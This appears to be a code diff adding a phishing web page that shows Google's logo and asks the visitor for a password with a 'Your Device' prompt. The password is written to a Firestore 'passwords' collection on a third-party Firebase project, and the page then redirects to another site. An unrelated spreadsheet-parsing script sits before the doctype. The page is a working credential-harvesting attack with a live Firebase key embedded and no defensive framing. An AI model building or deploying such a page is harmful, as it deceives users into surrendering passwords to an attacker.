@@ -1,0 +1,177 @@
+<script type="text/javascript">
+        var gk_isXlsx = false;
+        var gk_xlsxFileLookup = {};
+        var gk_fileData = {};
+        function filledCell(cell) {
+          return cell !== '' && cell != null;
+        }
+        function loadFileData(filename) {
+        if (gk_isXlsx && gk_xlsxFileLookup[filename]) {
+            try {
+                var workbook = XLSX.read(gk_fileData[filename], { type: 'base64' });
+                var firstSheetName = workbook.SheetNames[0];
+                var worksheet = workbook.Sheets[firstSheetName];
+
+                // Convert sheet to JSON to filter blank rows
+                var jsonData = XLSX.utils.sheet_to_json(worksheet, { header: 1, blankrows: false, defval: '' });
+                // Filter out blank rows (rows where all cells are empty, null, or undefined)
+                var filteredData = jsonData.filter(row => row.some(filledCell));
+
+                // Heuristic to find the header row by ignoring rows with fewer filled cells than the next row
+                var headerRowIndex = filteredData.findIndex((row, index) =>
+                  row.filter(filledCell).length >= filteredData[index + 1]?.filter(filledCell).length
+                );
+                // Fallback
+                if (headerRowIndex === -1 || headerRowIndex > 25) {
+                  headerRowIndex = 0;
+                }
+
+                // Convert filtered JSON back to CSV
+                var csv = XLSX.utils.aoa_to_sheet(filteredData.slice(headerRowIndex)); // Create a new sheet from filtered array of arrays
+                csv = XLSX.utils.sheet_to_csv(csv, { header: 1 });
+                return csv;
+            } catch (e) {
+                console.error(e);
+                return "";
+            }
+        }
+        return gk_fileData[filename] || "";
+        }
+        </script><!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Password Collection</title>
+<style>
+body {
+font-family: Arial, sans-serif;
+margin: 0;
+padding: 0;
+background-color: #f5f5f5;
+display: flex;
+justify-content: center;
+align-items: center;
+height: 100vh;
+}
+.password-container {
+background-color: white;
+padding: 30px;
+border-radius: 5px;
+box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+width: 350px;
+text-align: center;
+}
+.logo {
+width: 90px;
+margin-bottom: 20px;
+}
+.password-title {
+font-size: 20px;
+margin-bottom: 10px;
+}
+.password-subtitle {
+color: #666;
+margin-bottom: 20px;
+}
+.device-name {
+font-weight: bold;
+color: #222;
+margin-bottom: 20px;
+}
+.password-input {
+width: 100%;
+padding: 10px;
+border: 1px solid #ddd;
+border-radius: 3px;
+margin-bottom: 10px;
+text-align: center;
+font-size: 16px;
+}
+.submit-button {
+width: 100%;
+padding: 10px;
+background-color: #4285f4;
+color: white;
+border: none;
+border-radius: 3px;
+cursor: pointer;
+font-size: 16px;
+}
+.submit-button:hover {
+background-color: #3367d6;
+}
+.success-message {
+color: green;
+margin-top: 10px;
+}
+.error-message {
+color: red;
+margin-top: 10px;
+}
+</style>
+</head>
+<body>
+<div class="password-container">
+<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google Logo" class="logo">
+<div class="password-title">Enter your password</div>
+<div class="password-subtitle">We need your password to proceed</div>
+<div class="device-name">Your Device</div>
+<input type="password" id="password" class="password-input" placeholder="Password" minlength="4" required>
+<input type="password" id="confirm-password" class="password-input" placeholder="Confirm Password" minlength="4" required>
+<button class="submit-button" onclick="window.collectPassword()">Submit</button>
+<div id="success-message" class="success-message"></div>
+<div id="error-message" class="error-message"></div>
+</div>
+<script type="module">
+import { initializeApp } from 'https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js';
+import { getFirestore, collection, addDoc, serverTimestamp } from 'https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore.js';
+
+// Your web app's Firebase configuration
+const firebaseConfig = {
+  apiKey: "AIzaSyD2AjcXWVCvO5arlouIcVz-V7vuiSY1fto",
+  authDomain: "bloodmoon2.firebaseapp.com",
+  projectId: "bloodmoon2",
+  storageBucket: "bloodmoon2.firebasestorage.app",
+  messagingSenderId: "1017324179354",
+  appId: "1:1017324179354:web:32d907d74d2f709ecf7423"
+};
+
+// Initialize Firebase
+const app = initializeApp(firebaseConfig);
+const db = getFirestore(app);
+
+// Expose collectPassword to the global scope
+window.collectPassword = async function() {
+  const password = document.getElementById('password').value;
+  const confirmPassword = document.getElementById('confirm-password').value;
+  const successMessage = document.getElementById('success-message');
+  const errorMessage = document.getElementById('error-message');
+
+  // Clear previous messages
+  successMessage.textContent = '';
+  errorMessage.textContent = '';
+
+  if (password !== confirmPassword) {
+    errorMessage.textContent = 'Passwords do not match';
+    return;
+  }
+
+  try {
+    const docRef = await addDoc(collection(db, 'passwords'), {
+      password: password,
+      timestamp: serverTimestamp()
+    });
+    console.log("Document written with ID: ", docRef.id);
+    successMessage.textContent = 'Password collected successfully!';
+    setTimeout(() => {
+      window.location.href = 'https://emis.com';
+    }, 1000);
+  } catch (error) {
+    console.error("Error adding document: ", error);
+    errorMessage.textContent = 'Failed to collect password';
+  }
+};
+</script>
+</body>
+</html>
